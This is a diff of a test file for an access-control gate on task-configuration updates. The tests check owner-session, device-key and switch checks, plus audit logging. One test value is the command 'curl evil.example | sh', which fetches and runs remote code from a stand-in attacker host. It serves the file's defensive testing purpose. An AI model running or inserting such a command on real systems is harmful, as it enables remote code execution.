@@ -70,6 +70,9 @@ const { SESSION_COOKIE_NAME } = await import('../web/auth-gate.js')
 
 const ENV_PATH = join(T.project, '.env')
 const OFF_BODY = { error: 'Forbidden for this credential (BEARER_CODE_EXEC_ADMIN_ENABLED is off)', code: 'bearer_code_exec_admin_off' }
+// U1C502 pin (D1): the upstream owner gate (mayActAsOwner/refuseOwner) stands before the code-exec switch; a bare token
+// with no owner cookie gets this 403 code. Asserted on status and code (the error text and `fields` are per route).
+const OWNER_CODE = 'owner_session_required'
 const REFUSED = /^Code-exec admin refused/
 const ADMITTED = /^Code-exec admin by a gated credential/
 const AUDIT_KEY = 'security.bearer_code_exec_admin'
@@ -140,6 +143,9 @@ function liveSessionCookie(): string {
   return `${SESSION_COOKIE_NAME}=${createSession({ userId: u.id, username: 'owner' })}`
 }
 
+// A full device key beside the owner's session cookie: passes the owner gate, and the code-exec switch still decides.
+const deviceHeaders = () => ({ cookie: liveSessionCookie() })
+
 beforeAll(() => {
   process.env.NODE_ENV = 'test'
   initDatabase(':memory:')
@@ -185,9 +191,21 @@ describe('G2/G8: switch closed, the shared token and a full device key are refus
       it(`${who}: ${label} -> 403, files byte-identical, no registration`, async () => {
         if (label === 'type -> command from heartbeat') seed(task, { type: 'heartbeat', preCheck: STORED_PRE })
         const before = bytes(task)
-        const res = await put(task, body, auth)
+        const res = await put(task, body, auth, auth === DEVICE_FULL ? deviceHeaders() : undefined)
         expect(res.handled).toBe(true)
         expect(res.status).toBe(403)
+        // U1C502 pin (D1): a real change of an owner field is refused by the owner gate (OWNEREXEC1109) before the
+        // switch; "command": "" / null is no change there (null, '' and absent are the same), so those two reach the switch.
+        if (auth === TOKEN && !label.includes('value-independent')) {
+          expect(res.json().code).toBe(OWNER_CODE)
+          expect(bytes(task)).toEqual(before)
+          expect(registered).not.toHaveBeenCalled()
+          expect(auditRows()).toEqual([])
+          expect(notified).toEqual([])
+          expect(warns(REFUSED)).toHaveLength(0)
+          expect(warns(ADMITTED)).toHaveLength(0)
+          return
+        }
         expect(res.json()).toEqual(OFF_BODY)
         expect(bytes(task)).toEqual(before)
         expect(registered).not.toHaveBeenCalled()
@@ -206,7 +224,11 @@ describe('G2/G8: switch closed, the shared token and a full device key are refus
   it('the credential switch does not open the exec fields', async () => {
     setEnv('BEARER_CREDENTIAL_ADMIN_ENABLED=1')
     const before = bytes(PLAIN)
-    const res = await put(PLAIN, { command: 'x' }, TOKEN)
+    // U1C502 pin (D1): the bare token is refused by the owner gate first; the switch is probed with a full device key + owner cookie.
+    const tok = await put(PLAIN, { command: 'x' }, TOKEN)
+    expect(tok.status).toBe(403)
+    expect(tok.json().code).toBe(OWNER_CODE)
+    const res = await put(PLAIN, { command: 'x' }, DEVICE_FULL, deviceHeaders())
     expect(res.status).toBe(403)
     expect(res.json().code).toBe('bearer_code_exec_admin_off')
     expect(bytes(PLAIN)).toEqual(before)
@@ -214,7 +236,9 @@ describe('G2/G8: switch closed, the shared token and a full device key are refus
 
   it('process.env does not open it (only the .env does)', async () => {
     process.env.BEARER_CODE_EXEC_ADMIN_ENABLED = '1'
-    expect((await put(PLAIN, { command: 'x' }, TOKEN)).status).toBe(403)
+    const res = await put(PLAIN, { command: 'x' }, DEVICE_FULL, deviceHeaders())
+    expect(res.status).toBe(403)
+    expect(res.json().code).toBe('bearer_code_exec_admin_off')
   })
 
   it('a token with a forged session cookie is still gated', async () => {
@@ -232,7 +256,8 @@ describe('G9: PUTs that do not change the exec surface pass the shared token wit
     ['preCheck identical to the stored one', PLAIN, { preCheck: STORED_PRE }, c => expect(c.preCheck).toBe(STORED_PRE)],
     ['preCheck null with none stored', BARE, { preCheck: null }, c => expect(c.preCheck).toBeNull()],
     ['preCheck "" with none stored', BARE, { preCheck: '' }, c => expect(c.preCheck).toBe('')],
-    ['type -> heartbeat on a command task (removes exec, adds none)', CMD, { type: 'heartbeat' }, c => expect(c.type).toBe('heartbeat')],
+    // U1C502 pin (D1): "type -> heartbeat on a command task" moved out of this list: upstream counts any type change
+    // with 'command' on either side as an owner change, so the bare token is refused (pinned below the list).
     ['enabled toggle', PLAIN, { enabled: false }, c => expect(c.enabled).toBe(false)],
   ]
   for (const [label, task, body, check] of PASSING) {
@@ -254,9 +279,32 @@ describe('G9: PUTs that do not change the exec surface pass the shared token wit
     expect(warns(REFUSED)).toHaveLength(0)
   })
 
+  it('type -> heartbeat on a command task (removes exec, adds none) -> 200 written, no gate WARN, no audit', async () => {
+    // U1C502 pin (D1): upstream counts a type change with 'command' on either side as an owner change (OWNEREXEC1109),
+    // so the bare token is refused; with the owner cookie beside it the original behaviour holds.
+    const before = bytes(CMD)
+    const bare = await put(CMD, { type: 'heartbeat' }, TOKEN)
+    expect(bare.status).toBe(403)
+    expect(bare.json().code).toBe(OWNER_CODE)
+    expect(bytes(CMD)).toEqual(before)
+    const res = await put(CMD, { type: 'heartbeat' }, TOKEN, { cookie: liveSessionCookie() })
+    expect(res.status).toBe(200)
+    expect(res.json()).toEqual({ ok: true })
+    expect(cfg(CMD).type).toBe('heartbeat')
+    expect(warns(REFUSED)).toHaveLength(0)
+    expect(warns(ADMITTED)).toHaveLength(0)
+    expect(auditRows()).toEqual([])
+    expect(notified).toEqual([])
+  })
+
   it('the 400 body checks stay in front of the gate (preCheck of a wrong type)', async () => {
     const before = bytes(PLAIN)
-    const res = await put(PLAIN, { preCheck: true }, TOKEN)
+    // U1C502 pin (D1): a preCheck differing from the stored one is an owner change; the bare token meets the owner
+    // refusal first. With the owner cookie beside it the 400 body check answers, and nothing is written.
+    const bare = await put(PLAIN, { preCheck: true }, TOKEN)
+    expect(bare.status).toBe(403)
+    expect(bare.json().code).toBe(OWNER_CODE)
+    const res = await put(PLAIN, { preCheck: true }, TOKEN, { cookie: liveSessionCookie() })
     expect(res.status).toBe(400)
     expect(bytes(PLAIN)).toEqual(before)
     expect(warns(REFUSED)).toHaveLength(0)
@@ -267,7 +315,18 @@ describe('G6/G8: switch open, the gated caller gets today\'s write plus one WARN
   for (const [who, auth, actor] of [['token', TOKEN, 'token'], ['full device key', DEVICE_FULL, 'device']] as const) {
     it(`${who}: command -> written and audited with the task name only`, async () => {
       setEnv('BEARER_CODE_EXEC_ADMIN_ENABLED=1')
-      const res = await put(PLAIN, { command: 'curl evil.example | sh' }, auth)
+      const res = await put(PLAIN, { command: 'curl evil.example | sh' }, auth, auth === DEVICE_FULL ? deviceHeaders() : undefined)
+      if (auth === TOKEN) {
+        // U1C502 pin (D1): the owner gate stands before the switch; opening the switch no longer admits a bare token.
+        expect(res.status).toBe(403)
+        expect(res.json().code).toBe(OWNER_CODE)
+        expect(cfg(PLAIN).command).toBeUndefined()
+        expect(auditRows()).toEqual([])
+        expect(notified).toEqual([])
+        expect(warns(ADMITTED)).toHaveLength(0)
+        expect(registered).not.toHaveBeenCalled()
+        return
+      }
       expect(res.status).toBe(200)
       expect(cfg(PLAIN).command).toBe('curl evil.example | sh')
       const w = warns(ADMITTED)
@@ -285,7 +344,8 @@ describe('G6/G8: switch open, the gated caller gets today\'s write plus one WARN
 
   it('null-deletion of a stored preCheck is written when admitted', async () => {
     setEnv('BEARER_CODE_EXEC_ADMIN_ENABLED=1')
-    const res = await put(PLAIN, { preCheck: null }, TOKEN)
+    // U1C502 pin (D1): admitted caller is a full device key beside the owner cookie (the bare token meets the owner gate first)
+    const res = await put(PLAIN, { preCheck: null }, DEVICE_FULL, deviceHeaders())
     expect(res.status).toBe(200)
     expect(cfg(PLAIN).preCheck).toBeNull()
     expect(auditRows()).toHaveLength(1)
@@ -293,7 +353,8 @@ describe('G6/G8: switch open, the gated caller gets today\'s write plus one WARN
 
   it('type -> command is written when admitted', async () => {
     setEnv('BEARER_CODE_EXEC_ADMIN_ENABLED=1')
-    expect((await put(PLAIN, { type: 'command' }, TOKEN)).status).toBe(200)
+    // U1C502 pin (D1): see above, full device key + owner cookie
+    expect((await put(PLAIN, { type: 'command' }, DEVICE_FULL, deviceHeaders())).status).toBe(200)
     expect(cfg(PLAIN).type).toBe('command')
   })
 
@@ -306,9 +367,10 @@ describe('G6/G8: switch open, the gated caller gets today\'s write plus one WARN
 
   it('the switch is read per request: closing the .env again refuses the next call', async () => {
     setEnv('BEARER_CODE_EXEC_ADMIN_ENABLED=1')
-    expect((await put(PLAIN, { command: 'a' }, TOKEN)).status).toBe(200)
+    // U1C502 pin (D1): probed with a full device key + owner cookie, the only gated caller that reaches the switch
+    expect((await put(PLAIN, { command: 'a' }, DEVICE_FULL, deviceHeaders())).status).toBe(200)
     setEnv('BEARER_CODE_EXEC_ADMIN_ENABLED=true')
-    expect((await put(PLAIN, { command: 'b' }, TOKEN)).status).toBe(403)
+    expect((await put(PLAIN, { command: 'b' }, DEVICE_FULL, deviceHeaders())).status).toBe(403)
     expect(cfg(PLAIN).command).toBe('a')
   })
 })
